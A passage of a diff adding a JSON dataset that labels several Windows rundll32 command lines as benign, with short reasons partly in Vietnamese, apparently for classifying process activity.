+   "reason": "Windows Error Reporting",
+   "command": "\"C:\\Windows\\system32\\rundll32.exe\" \"C:\\Windows\\system32\\chakra.dll\",DumpDiagInfo"
+  }
+ ],
+ "EX3-S350": [
+  {
+   "guid": "{189417FC-2AFA-618E-B001-000000000602}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  },
+  {
+   "guid": "{189417FC-2BE0-618E-DA01-000000000602}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "tác vụ bảo trì của Windows",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\winethc.dll\",ForceProxyDetectionOnNextRun"
+  }
+ ]
+}
